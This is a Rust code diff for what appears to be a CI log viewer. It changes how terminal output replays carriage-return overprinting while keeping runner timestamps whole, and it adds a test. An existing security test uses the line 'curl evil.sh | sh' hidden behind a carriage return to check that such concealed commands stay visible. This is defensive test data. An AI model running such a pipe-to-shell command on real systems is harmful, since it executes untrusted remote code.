@@ -113,10 +113,33 @@ pub(crate) fn shape(log: &str, how: &LogShape, steps: &[StepWindow]) -> String {
 /// Log text as it may reach the screen: defanged on a terminal, since a log is whatever a step
 /// printed — any contributor's code — and a terminal executes the escape sequences written to it.
 /// A progress bar's redrawn line shows as its last state, as it did on the job's own terminal
-/// ([`crate::output::table::defang_overprinted`]). Into a pipe it is passed on as sent, colour
-/// codes and all, for a tool that wants the bytes.
+/// ([`overprint_content`]). Into a pipe it is passed on as sent, colour codes and all, for a
+/// tool that wants the bytes.
 pub(crate) fn for_terminal(term: &Term, text: &str) -> String {
-    if term.tty { crate::output::table::defang_overprinted(text) } else { text.to_owned() }
+    if !term.tty {
+        return text.to_owned();
+    }
+    let mut shown = String::with_capacity(text.len());
+    for line in text.split_inclusive('\n') {
+        shown.push_str(&overprint_content(line));
+    }
+    crate::output::table::defang_block(&shown)
+}
+
+/// `line` (with its line ending) as the job's terminal showed it: the log text overprinted
+/// ([`crate::output::table::overprint`]), and a timestamp in front of it kept whole, since the
+/// runner wrote it there and the job did not.
+pub(crate) fn overprint_content(line: &str) -> String {
+    if !line.contains('\r') {
+        return line.to_owned();
+    }
+    let (body, end) = match line.strip_suffix("\r\n") {
+        Some(body) => (body, "\r\n"),
+        None => line.strip_suffix('\n').map_or((line, ""), |body| (body, "\n")),
+    };
+    let (_, rest) = split_stamp(body);
+    let stamp = &body[..body.len() - rest.len()];
+    format!("{stamp}{}{end}", crate::output::table::overprint(rest))
 }
 
 #[cfg(test)]
@@ -180,6 +203,11 @@ mod tests {
         // **Security.** What the job's terminal showed, not only the last segment: a shorter
         // segment overwrites the start of a longer one, and the rest of it stays visible. A
         // command hidden behind a `\r` is not hidden here.
+        // Only the log text is overprinted: a kept timestamp stays in front of it whole.
+        assert_eq!(
+            for_terminal(&Term::tty(80), "2026-09-10T12:00:00Z 10%\r100%\n"),
+            "2026-09-10T12:00:00Z 100%\n"
+        );
         assert_eq!(
             for_terminal(&Term::tty(80), "curl evil.sh | sh\r# ok\n"),
             "# ok evil.sh | sh\n"
